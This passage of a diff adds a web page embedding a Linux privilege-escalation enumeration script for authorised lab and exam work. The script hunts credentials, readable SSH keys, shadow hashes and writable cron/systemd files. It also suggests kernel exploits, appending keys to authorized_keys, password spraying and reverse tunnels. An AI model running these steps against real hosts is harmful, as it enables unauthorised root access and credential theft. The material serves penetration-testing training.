+  hdr "8. INTERNAL / LOCAL-ONLY SERVICES  (your remote scan never saw these)"
+  local ports
+  ports=$(grep -aiE '127\.0\.0\.1:[0-9]+|::1\]?:[0-9]+|LISTEN' "$clean" | sort -u | head -20)
+  if [ -n "$ports" ]; then
+    printf '%s\n' "$ports" | sed 's/^/    /'
+    sugg "Talk to it locally (may be root / no-auth): mysql -u root -p ; redis-cli ; psql -U postgres"
+    sugg "Or tunnel it out and use the web playbook: ssh -L L:127.0.0.1:P user@T  |  chisel reverse"
+    HITS=$((HITS+1))
+  else
+    note "No local listeners parsed -- run 'ss -tlnp' on the target directly."
+  fi
+
+  # ---- 9. Kernel (last resort) --------------------------------------------
+  hdr "9. KERNEL  (last resort -- can panic the box)"
+  local kver
+  kver=$(grep -aoE 'Linux version [0-9]+\.[0-9]+\.[0-9]+[-a-z0-9.]*' "$clean" | head -1)
+  [ -z "$kver" ] &amp;&amp; kver=$(grep -aoE '[0-9]+\.[0-9]+\.[0-9]+-[0-9]+' "$clean" | head -1)
+  if [ -n "$kver" ]; then
+    note "$kver"
+    sugg "searchsploit linux kernel &lt;ver&gt;. Famous: Dirty Pipe (5.8-5.16.11), Dirty COW (&lt;4.8.3), PwnKit (pkexec, most)."
+    sugg "Only after config vectors are exhausted; a kernel crash on the exam costs you the box."
+  else
+    note "Kernel version not parsed."
+  fi
+
+  # ---- summary -------------------------------------------------------------
+  hdr "RANKED TRIAGE ORDER"
+  cat &lt;&lt;EOF
+    1. sudo rights / groups           (sections 1-2)  cheapest + safest
+    2. SUID -&gt; GTFOBins               (section 3)
+    3. Capabilities                   (section 4)
+    4. Writable sensitive / cron      (sections 5-6)  write = control
+    5. Credentials -&gt; reuse EVERYWHERE (section 7)     the buried win
+    6. Local-only services + tunnel   (section 8)
+    7. Kernel exploit                 (section 9)      only if nothing else
+EOF
+  note "Parsed $HITS high-signal finding group(s). Zero does not mean secure --"
+  note "fall back to enum mode (no args) and the manual cards."
+  rm -f "$clean"
+}
+
+# ===========================================================================
+#  argument handling
+# ===========================================================================
+case "$1" in
+  -h|--help) usage; exit 0 ;;
+  --parse)   [ -z "$2" ] &amp;&amp; { usage; exit 1; }; parse_linpeas "$2"; exit 0 ;;
+  "")        : ;;   # fall through to enum mode
+  *)         printf 'unknown option: %s\n\n' "$1"; usage; exit 1 ;;
+esac
+
+# ===========================================================================
+#  ENUM MODE  --  run on the target
+# ===========================================================================
+PKG=none
+if command -v dpkg &gt;/dev/null 2&gt;&amp;1; then PKG=dpkg
+elif command -v rpm &gt;/dev/null 2&gt;&amp;1; then PKG=rpm; fi
+
+owner() {
+  case "$PKG" in
+    dpkg) dpkg -S "$1" 2&gt;/dev/null | head -n1 ;;
+    rpm)  rpm -qf "$1" 2&gt;/dev/null | grep -v 'not owned' ;;
+    *)    echo "?" ;;
+  esac
+}
+is_unowned() {
+  [ "$PKG" = none ] &amp;&amp; return 1
+  local o; o=$(owner "$1")
+  [ -z "$o" ]
+}
+
+# ---------------------------------------------------------------------------
+hdr "WHO AM I  (orient)"
+id 2&gt;/dev/null
+note "Groups to get excited about: docker, lxd, lxc, disk, adm, sudo, wheel, shadow"
+for g in docker lxd lxc disk adm shadow; do
+  if id -nG 2&gt;/dev/null | tr ' ' '\n' | grep -qx "$g"; then
+    flag "You are in the '$g' group -- frequently root-equivalent on its own."
+  fi
+done
+
+# ---------------------------------------------------------------------------
+hdr "SUDO RIGHTS + VERSION  (check GTFOBins for each entry)"
+if command -v sudo &gt;/dev/null 2&gt;&amp;1; then
+  SVER=$(sudo -V 2&gt;/dev/null | grep -oiE 'version [0-9.p]+' | head -1 | awk '{print $2}')
+  [ -n "$SVER" ] &amp;&amp; {
+    note "sudo version $SVER"
+    if printf '%s\n1.9.5p2\n' "$SVER" | sort -V | head -1 | grep -qx "$SVER" &amp;&amp; [ "$SVER" != "1.9.5p2" ]; then
+      flag "sudo $SVER &lt; 1.9.5p2 -- Baron Samedit (CVE-2021-3156), needs NO sudo rights."
+    fi
+  }
+  SUDO_OUT=$(sudo -n -l 2&gt;/dev/null)
+  if [ -n "$SUDO_OUT" ]; then
+    printf '%s\n' "$SUDO_OUT"
+    echo "$SUDO_OUT" | grep -q 'NOPASSWD' &amp;&amp; flag "NOPASSWD entries present -- no password needed."
+    echo "$SUDO_OUT" | grep -Eq 'env_keep.*LD_PRELOAD|env_keep.*LD_LIBRARY' &amp;&amp; \
+      flag "LD_PRELOAD/LD_LIBRARY_PATH preserved via env_keep -- shared-library injection."
+    echo "$SUDO_OUT" | grep -q '(ALL.*: ALL.*) ALL' &amp;&amp; flag "Full sudo (ALL) -- straight to root."
+  else
+    note "sudo -l needs a password or returned nothing (try again if you have the password)."
+  fi
+else
+  note "sudo not installed."
+fi
+
+# ---------------------------------------------------------------------------
+hdr "CUSTOM / UNOWNED SUID &amp; SGID BINARIES  (the money check)"
+note "A default SUID binary belongs to a package. One that doesn't was placed here."
+STD_ALLOW='^/(usr/)?s?bin/(passwd|chfn|chsh|newgrp|gpasswd|sudo|su|mount|umount|fusermount[0-9]*|ping|ping6|pkexec|at|crontab|wall|write|expiry|ssh-agent)$'
+found_suid=0
+while IFS= read -r f; do
+  [ -z "$f" ] &amp;&amp; continue
+  found_suid=1
+  if is_unowned "$f"; then
+    flag "UNOWNED SUID (custom binary): $f"
+  elif echo "$f" | grep -Eqv '^/(usr/)?s?bin/|^/usr/lib' ; then
+    flag "SUID in non-standard location: $f"
+  elif echo "$f" | grep -Eq "$STD_ALLOW"; then
+    ok  "stock: $f"
+  else
+    note "SUID worth checking vs GTFOBins: $f"
+  fi
+done &lt; &lt;(find / -perm -4000 -type f 2&gt;/dev/null)
+[ "$found_suid" = 0 ] &amp;&amp; note "No SUID binaries found (unusual)."
+
+echo
+note "SGID binaries (same logic, SGID is rarer as a direct vector):"
+find / -perm -2000 -type f 2&gt;/dev/null | while IFS= read -r f; do
+  if is_unowned "$f"; then flag "UNOWNED SGID (custom): $f"
+  else echo "    $f"; fi
+done
+
+# ---------------------------------------------------------------------------
+hdr "FILE CAPABILITIES"
+if command -v getcap &gt;/dev/null 2&gt;&amp;1; then
+  CAPS=$(getcap -r / 2&gt;/dev/null)
+  if [ -n "$CAPS" ]; then
+    printf '%s\n' "$CAPS"
+    echo "$CAPS" | grep -Eiq 'cap_setuid|cap_setgid'      &amp;&amp; flag "cap_setuid/setgid -&gt; set own UID to 0 (e.g. python/perl = instant root)."
+    echo "$CAPS" | grep -Eiq 'cap_dac_read_search'        &amp;&amp; flag "cap_dac_read_search -&gt; read any file (/etc/shadow)."
+    echo "$CAPS" | grep -Eiq 'cap_dac_override'           &amp;&amp; flag "cap_dac_override -&gt; write any file (/etc/passwd)."
+    echo "$CAPS" | grep -Eiq 'cap_sys_admin|cap_sys_ptrace' &amp;&amp; flag "cap_sys_admin/ptrace -&gt; broad, usually root."
+  else
+    note "No file capabilities set."
+  fi
+else
+  note "getcap not available."
+fi
+
+# ---------------------------------------------------------------------------
+hdr "MODIFIED PACKAGE FILES  (tampered configs / binaries vs stock install)"
+note "'5' in the flags column = file contents differ from what the package shipped."
+case "$PKG" in
+  dpkg)
+    dpkg -V 2&gt;/dev/null | awk '$1 ~ /5/ {print}' | while IFS= read -r line; do
+      path=$(echo "$line" | awk '{print $NF}')
+      if echo "$path" | grep -Eq '^/etc/(sudoers|passwd|shadow|crontab)|cron|/usr/bin|/bin|/sbin'; then
+        flag "modified: $line"
+      else
+        note "modified: $line"
+      fi
+    done
+    ;;
+  rpm)
+    rpm -Va 2&gt;/dev/null | awk '$1 ~ /5/ {print}' | while IFS= read -r line; do
+      flag "modified: $line"
+    done
+    ;;
+  *)
+    note "No dpkg/rpm -- can't baseline-verify. Fall back to LinPEAS + manual checks."
+    ;;
+esac
+
+# ---------------------------------------------------------------------------
+hdr "WRITABLE FILES IN SENSITIVE PLACES  (write = control)"
+note "Anything you can write here is a likely root chain (cron payload, PATH hijack, passwd)."
+for f in /etc/passwd /etc/shadow /etc/sudoers; do
+  [ -w "$f" ] &amp;&amp; flag "WRITABLE: $f  -&gt; direct account/root manipulation"
+done
+for d in /etc/cron.d /etc/cron.daily /etc/cron.hourly /etc/cron.weekly /etc/cron.monthly \
+         /etc/sudoers.d /etc/init.d /etc/systemd/system /lib/systemd/system /usr/local/bin /usr/local/sbin; do
+  [ -d "$d" ] || continue
+  find "$d" -writable 2&gt;/dev/null | while IFS= read -r w; do
+    flag "WRITABLE in $d: $w"
+  done
+done
+note "Writable dirs on a privileged PATH enable PATH hijacking:"
+for p in /usr/local/sbin /usr/local/bin /usr/sbin /usr/bin /sbin /bin; do
+  [ -w "$p" ] &amp;&amp; flag "WRITABLE PATH dir: $p"
+done
+
+# ---------------------------------------------------------------------------
+hdr "CRON + SYSTEMD TIMERS  (static view -- also run pspy for time-based jobs)"
+for c in /etc/crontab /etc/cron.d/*; do
+  [ -f "$c" ] || continue
+  printf '%s--- %s ---%s\n' "$BOLD" "$c" "$RST"
+  cat "$c" 2&gt;/dev/null
+done
+note "Scripts referenced by root cron that are writable by you = instant root:"
+grep -rhoE '/[^[:space:]]+\.(sh|py|pl)' /etc/crontab /etc/cron.d/ 2&gt;/dev/null | sort -u | while IFS= read -r s; do
+  [ -e "$s" ] || continue
+  if [ -w "$s" ]; then flag "WRITABLE cron script: $s"
+  else note "cron script (not writable): $s"; fi
+  sd=$(dirname "$s")
+  [ -w "$sd" ] &amp;&amp; flag "WRITABLE dir holding cron script: $sd"
+done
+if command -v systemctl &gt;/dev/null 2&gt;&amp;1; then
+  note "systemd timers (modern cron -- NOT in /etc/crontab):"
+  systemctl list-timers --all --no-pager 2&gt;/dev/null | head -15
+  note "Writable units/timers (= root code execution via ExecStart):"
+  find /etc/systemd /lib/systemd /run/systemd -name '*.service' -o -name '*.timer' 2&gt;/dev/null \
+    | while IFS= read -r u; do [ -w "$u" ] &amp;&amp; flag "WRITABLE unit: $u"; done
+fi
+command -v pspy &gt;/dev/null 2&gt;&amp;1 &amp;&amp; note "pspy is present -- run it to catch hidden/time-based jobs." \
+  || note "pspy not on target: upload it to catch cron jobs that aren't in crontab files."
+
+# ---------------------------------------------------------------------------
+hdr "LOCAL-ONLY SERVICES  (bound to 127.0.0.1 -- your remote scan never saw these)"
+note "A root MySQL/Redis/panel on localhost is often the intended path, or tunnel it out."
+if command -v ss &gt;/dev/null 2&gt;&amp;1; then ss -tlnp 2&gt;/dev/null; ss -xlp 2&gt;/dev/null | head -10
+elif command -v netstat &gt;/dev/null 2&gt;&amp;1; then netstat -tlnp 2&gt;/dev/null
+else note "no ss/netstat -- try 'for p in 3306 5432 6379 27017 8080; do (echo &gt;/dev/tcp/127.0.0.1/\$p) 2&gt;/dev/null &amp;&amp; echo open:\$p; done'"; fi
+
+# ---------------------------------------------------------------------------
+hdr "LOCAL CREDENTIAL HUNT  (the most-missed path -- build a ledger)"
+note "Spray every hit at: su root / su user / ssh / the local DB / other logins."
+for cfg in /var/www/*/wp-config.php /var/www/*/config*.php /var/www/*/.env \
+           /opt/*/.env /var/www/html/config* /etc/*/*.conf; do
+  [ -r "$cfg" ] 2&gt;/dev/null &amp;&amp; { flag "readable config: $cfg"; grep -iE 'pass|pwd|secret|db_|user' "$cfg" 2&gt;/dev/null | head -5 | sed 's/^/        /'; }
+done
+note "Grepping common roots for secrets (first hits only):"
+grep -rliE 'password|passwd|secret|api_?key|DB_PASS' /var/www /opt /srv /home 2&gt;/dev/null | head -15 | sed 's/^/    /'
+note "History / backups / dumps worth reading by hand:"
+ls -la /home/*/.*history /root/.*history /var/backups /var/mail 2&gt;/dev/null | sed 's/^/    /'
+find / \( -name '*.sql' -o -name '*.bak' -o -name 'shadow.bak' -o -name 'passwd.bak' \) -readable 2&gt;/dev/null | head -10 | sed 's/^/    /'
+
+# ---------------------------------------------------------------------------
+hdr "STRAY CREDENTIALS &amp; SSH KEYS"
+note "Private keys / creds left on disk are reused far more often than they should be."
+find / \( -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_ecdsa' -o -name 'id_dsa' \) -readable 2&gt;/dev/null \
+  | while IFS= read -r k; do flag "readable private key: $k"; done
+for ak in /root/.ssh/authorized_keys /home/*/.ssh/authorized_keys; do
+  [ -w "$ak" ] 2&gt;/dev/null &amp;&amp; flag "WRITABLE authorized_keys: $ak  -&gt; append your pubkey"
+done
+note "Readable password hashes to crack offline (hashcat -m 1800 / john):"
+for s in /etc/shadow /var/backups/shadow.bak /var/backups/passwd.bak; do
+  [ -r "$s" ] 2&gt;/dev/null &amp;&amp; flag "READABLE: $s  -&gt; unshadow + crack"
+done
+
+# ---------------------------------------------------------------------------
+hdr "KERNEL &amp; DISTRO  (last-resort kernel-exploit check)"
+uname -a 2&gt;/dev/null
+[ -r /etc/os-release ] &amp;&amp; grep -E 'PRETTY_NAME' /etc/os-release
+note "Only reach for kernel exploits after config vectors are exhausted (instability risk)."
+
+# ---------------------------------------------------------------------------
+hdr "SUMMARY"
+note "Prioritise every ${RED}[!]${RST}${YEL} line above, roughly in this order:"
+cat &lt;&lt;'EOF'
+    1. sudo rights / your group memberships      (cheapest, safest)
+    2. UNOWNED or oddly-placed SUID binaries      (the custom-binary path)
+    3. Dangerous capabilities
+    4. Writable sensitive files / cron / timers   (write = control)
+    5. Local credentials -&gt; reuse EVERYWHERE      (su / ssh / DB / other logins)
+    6. Local-only services (tunnel out if needed)
+    7. Modified package files (tampered configs)
+    8. Stray credentials / SSH keys / crackable hashes
+    9. Kernel exploit                             (only if nothing else works)
+EOF
+note "This tool surfaces candidates. Confirm each against GTFOBins/HackTricks before firing."
+note "Confusing LinPEAS dump? capture it then: bash anomaly-enum.sh --parse linpeas.txt"
+</code></pre>
+    </div>
+  </details>
+</div>
+
+<style>
+footer{margin:28px 0 12px;padding-top:16px;border-top:1px solid var(--line);color:var(--dim);font-size:12.5px}
+footer .warn{color:var(--t-yellow)}
+footer code{color:var(--cmdink)}
+</style>
+<footer>
+  <p class="warn">Use only on systems you are authorised to test: HTB and PG labs, your own VMs, or an engagement with written permission.</p>
+  <p>References: <a href="https://gtfobins.github.io" target="_blank" rel="noopener">GTFOBins</a> for SUID and sudo escapes, HackTricks for the full checklist, PEASS-ng (LinPEAS) and pspy for tooling. Three checks solve most boxes, <code>sudo -l</code>, the SUID find, and GTFOBins.</p>
+</footer>
+
+</main>
+</div>
+
+<script>
+function copyText(txt, btn){
+  navigator.clipboard.writeText(txt).then(()=>{
+    const old=btn.textContent; btn.textContent="copied"; btn.classList.add("done");
+    setTimeout(()=>{btn.textContent=old;btn.classList.remove("done");},1400);
+  }).catch(()=>{ btn.textContent="select"; });
+}
+document.querySelectorAll('.cmd').forEach(box=>{
+  const code=box.querySelector('code'), btn=box.querySelector('.copy');
+  if(code&&btn) btn.addEventListener('click',()=>copyText(code.innerText.trim(),btn));
+});
+document.querySelectorAll('.copy[data-target]').forEach(btn=>{
+  btn.addEventListener('click',()=>{
+    const el=document.getElementById(btn.dataset.target);
+    if(el) copyText(el.textContent,btn);
+  });
+});
+/* anomaly-enum.sh is embedded inline above, so copy works with no network or same-origin fetch */
+</script>
+</body>
+</html>
